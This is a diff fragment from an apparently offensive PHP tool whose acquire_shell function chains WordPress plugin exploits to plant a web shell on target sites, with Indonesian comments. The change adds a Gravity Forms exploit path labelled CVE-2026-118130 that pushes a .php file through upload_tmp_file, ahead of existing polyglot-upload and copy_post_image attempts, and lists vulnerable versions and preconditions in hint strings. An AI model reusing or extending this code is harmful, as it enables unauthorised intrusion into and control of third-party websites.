@@ -110,16 +110,19 @@ function acquire_shell(Http $h, array $opts, array $recon = [], &$candidates = n
              return try_activitypub($h, $opts, $uploadsUrl, $v !== null && version_compare($v, '9.4.3', '>'), $v);
          },
          'hint' => 'butuh plugin aktif + post komentar open + payload server ke-reach target (versi <= 9.4.4; atau --ap-url)'],
-        ['slug' => 'gravityforms', 'type' => 'gravityforms (form upload polyglot / copy_post_image .php)',
+        ['slug' => 'gravityforms', 'type' => 'gravityforms (upload_tmp_file .php / form upload polyglot / copy_post_image .php)',
          'fn' => function () use ($h, $shellName, $opts, $recon, $uploadsUrl) {
              $v = $recon['plugins']['gravityforms']['version'] ?? null;
              $patched = $v !== null && version_compare($v, '3.2.1', '>');
+             // CVE-2026-118130: upload_tmp_file (field hidden + allow-list segmen kosong) -> .php di tmp
+             $url = gf_try_upload_tmp_file($h, $shellName, $opts, $uploadsUrl, $patched, $v);
+             if ($url) return $url;
              $url = try_gravityforms($h, $shellName, $opts, $uploadsUrl, $patched, $v);
              if ($url) return $url;
              // CVE-2026-121566: form post (post_image) -> copy_post_image nge-copy .php ke media dir
              return gf_try_copy_post_image($h, $shellName, $opts, $uploadsUrl, $patched, $v);
          },
-         'hint' => 'butuh halaman form GF: field File Upload (polyglot) ATAU field post_image (copy_post_image -> media dir .php; versi <= 3.2.2)'],
+         'hint' => 'butuh halaman form GF: field File Upload hidden + allow-list segmen kosong (upload_tmp_file, <= 3.2.1), field File Upload (polyglot), ATAU field post_image (copy_post_image -> media dir .php; <= 3.2.2)'],
         ['slug' => 'wp-rocket', 'type' => 'wp-rocket (beacon font -> Host Fonts Locally)',
          'heavy' => true, // spawn TLS payload server
          'fn' => function () use ($h, $shellName, $opts, $recon, $uploadsUrl) {
